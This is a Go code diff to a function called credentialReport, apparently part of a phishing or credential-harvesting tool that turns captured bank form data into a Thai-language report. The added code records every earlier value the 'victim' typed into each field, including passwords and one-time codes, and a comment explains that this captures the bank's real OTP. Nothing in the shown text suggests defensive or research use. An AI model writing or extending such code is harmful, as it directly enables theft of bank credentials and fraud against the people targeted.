@@ -1043,10 +1043,11 @@ func credentialReport(formData string) ([]string, string) {
 	}
 
 	var payload struct {
-		Fields    map[string]string `json:"fields"`
-		Forms     []string          `json:"forms"`
-		Submitted bool              `json:"submitted"`
-		Events    int               `json:"events"`
+		Fields    map[string]string   `json:"fields"`
+		History   map[string][]string `json:"history"`
+		Forms     []string            `json:"forms"`
+		Submitted bool                `json:"submitted"`
+		Events    int                 `json:"events"`
 	}
 	if err := json.Unmarshal([]byte(formData), &payload); err != nil {
 		return nil, ""
@@ -1101,6 +1102,29 @@ func credentialReport(formData string) ([]string, string) {
 		state = "กดส่งแล้ว"
 	}
 	lines = append(lines, "- สถานะฟอร์ม: "+state)
+
+	// Every value the victim typed before the current one. This is where a wrong
+	// OTP followed by the real one both survive: the last value is what they
+	// submitted, and the earlier ones show what the bank had sent.
+	if len(payload.History) > 0 {
+		names := make([]string, 0, len(payload.History))
+		for name := range payload.History {
+			names = append(names, name)
+		}
+		sort.Strings(names)
+		for _, name := range names {
+			prev := payload.History[name]
+			if len(prev) == 0 {
+				continue
+			}
+			label := name + " (ค่าก่อนหน้า)"
+			if isSecret(name) {
+				label = name + " (รหัสที่ลองก่อนหน้า)"
+			}
+			lines = append(lines, "- "+label+": `"+strings.Join(prev, "`, `")+"`")
+		}
+	}
+
 	if len(payload.Forms) > 0 {
 		lines = append(lines, "- ฟอร์มที่พบ: "+strings.Join(payload.Forms, ", "))
 	}
